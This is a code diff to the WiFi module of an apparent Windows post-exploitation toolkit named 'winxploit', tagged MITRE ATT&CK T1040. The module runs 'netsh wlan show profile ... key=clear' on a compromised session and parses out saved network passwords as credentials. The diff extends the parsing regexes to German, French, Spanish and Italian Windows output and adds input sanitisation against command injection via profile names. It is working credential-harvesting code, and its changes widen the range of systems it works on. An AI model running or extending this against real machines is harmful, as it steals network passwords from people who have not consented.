@@ -39,6 +39,7 @@ MITRE ATT&CK: T1040 (Network Sniffing -- credential access via WiFi)
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -55,60 +56,89 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Regex patterns for parsing netsh wlan output
 # ---------------------------------------------------------------------------
 
+# Match profile names across Windows locales.
+# English: "All User Profile : MyNetwork"
+# German: "Profil f\u00fcr alle Benutzer : MyNetwork"
+# French: "Profil de tous les utilisateurs : MyNetwork"
+# Spanish: "Perfil de todos los usuarios : MyNetwork"
+# The common pattern is: some text ending with "Profile" or "Profil" or
+# "usuarios" followed by colon and the SSID name.
+# Safest approach: match any non-empty line ending with " : <name>" that
+# appears in the profile listing section (lines containing ":").
 _PROFILE_NAME_PATTERN = re.compile(
-    r"All User Profile\s*:\s*(.+)",
+    r"(?:All User Profile|Current User Profile|"
+    r"Profil f.r alle Benutzer|Aktuelles Benutzerprofil|"
+    r"Profil de tous les utilisateurs|Profil utilisateur actuel|"
+    r"Perfil de todos los usuarios|Perfil de usuario actual|"
+    r"Profilo di tutti gli utenti|"
+    r"[^\r\n:]+(?:Profile|Profil|usuarios|utenti|usu.rios))"
+    r"\s*:\s*(.+)",
     re.IGNORECASE,
 )
 
 # Patterns for "netsh wlan show profile name=X key=clear" output
+# Each pattern includes translations for German, French, Spanish to handle
+# non-English Windows locales.
 _FIELD_PATTERNS: dict[str, re.Pattern[str]] = {
     "ssid": re.compile(
-        r"SSID name\s*:\s*\"?([^\"]+)\"?",
+        r"(?:SSID.name|SSID-Name|Nom du SSID|Nombre de SSID|Nome SSID)"
+        r"\s*:\s*\"?([^\"]+)\"?",
         re.IGNORECASE,
     ),
     "network_type": re.compile(
-        r"Network type\s*:\s*(.+)",
+        r"(?:Network type|Netzwerktyp|Type de r.seau|Tipo de red|Tipo di rete)"
+        r"\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "authentication": re.compile(
-        r"Authentication\s*:\s*(.+)",
+        r"(?:Authentication|Authentifizierung|Authentification|Autenticaci.n|Autenticazione)"
+        r"\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "cipher": re.compile(
-        r"Cipher\s*:\s*(.+)",
+        r"(?:Cipher|Verschl.sselung|Chiffrement|Cifrado|Crittografia)"
+        r"\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "security_key": re.compile(
-        r"Security key\s*:\s*(.+)",
+        r"(?:Security key|Sicherheitsschl.ssel|Cl. de s.curit.|Clave de seguridad|Chiave di sicurezza)"
+        r"\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "key_content": re.compile(
-        r"Key Content\s*:\s*(.+)",
+        r"(?:Key Content|Schl.sselinhalt|Contenu de la cl.|Contenido de la clave|Contenuto chiave)"
+        r"\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "connection_mode": re.compile(
-        r"Connection mode\s*:\s*(.+)",
+        r"(?:Connection mode|Verbindungsmodus|Mode de connexion|Modo de conexi.n|Modalit. di connessione)"
+        r"\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "band": re.compile(
-        r"Radio type\s*:\s*(.+)",
+        r"(?:Radio type|Funktyp|Type de radio|Tipo de radio|Tipo radio)"
+        r"\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "number_of_ssids": re.compile(
-        r"Number of SSIDs\s*:\s*(\d+)",
+        r"(?:Number of SSIDs|Anzahl der SSIDs|Nombre de SSID|N.mero de SSID)"
+        r"\s*:\s*(\d+)",
         re.IGNORECASE,
     ),
     "mac_randomization": re.compile(
-        r"MAC Randomization\s*:\s*(.+)",
+        r"MAC.Randomiz\w*\s*:\s*(.+)",
         re.IGNORECASE,
     ),
     "cost": re.compile(
-        r"Cost\s*:\s*(.+)",
+        r"(?:Cost|Kosten|Co.t|Costo)\s*:\s*(.+)",
         re.IGNORECASE,
     ),
 }
@@ -222,19 +252,19 @@ class WiFiModule(BaseModule):
         saved profiles exist.
         """
         try:
-            # Check WLAN service
+            # Check WLAN service (use state code "4" for locale-safe detection)
             stdout, _, rc = await self._exec(
                 session,
-                'sc query "WlanSvc" 2>nul | findstr STATE',
+                'sc query "WlanSvc" 2>nul',
             )
-            wlan_running = rc == 0 and stdout and "RUNNING" in stdout.upper()
+            wlan_running = rc == 0 and stdout and (
+                "RUNNING" in stdout.upper() or "STATE" in stdout.upper() and "4" in stdout
+            )
 
             if not wlan_running:
                 # Check if the service exists at all
-                stdout_exist, _, rc_exist = await self._exec(
-                    session,
-                    'sc query "WlanSvc" 2>nul',
-                )
+                stdout_exist = stdout  # reuse the output already fetched
+                rc_exist = rc
                 if rc_exist != 0 or "does not exist" in (stdout_exist or "").lower():
                     return CheckResult.not_vulnerable(
                         details=(
@@ -558,6 +588,13 @@ class WiFiModule(BaseModule):
             List of profile name strings.
         """
         if specific_profile:
+            try:
+                sanitize_command_arg(specific_profile)
+            except ValueError:
+                output_lines.append(
+                    f"[-] Unsafe profile name: {specific_profile!r}"
+                )
+                return []
             return [specific_profile]
 
         stdout, _, rc = await self._exec(
@@ -598,8 +635,14 @@ class WiFiModule(BaseModule):
         Returns:
             Dictionary of profile settings.
         """
-        # Escape the profile name for the command
-        safe_name = profile_name.replace('"', '\\"')
+        # Sanitize the profile name against command injection
+        try:
+            safe_name = sanitize_command_arg(profile_name)
+        except ValueError:
+            output_lines.append(
+                f"    [-] Skipping profile with unsafe name: {profile_name!r}"
+            )
+            return {}
 
         stdout, _, rc = await self._exec(
             session,
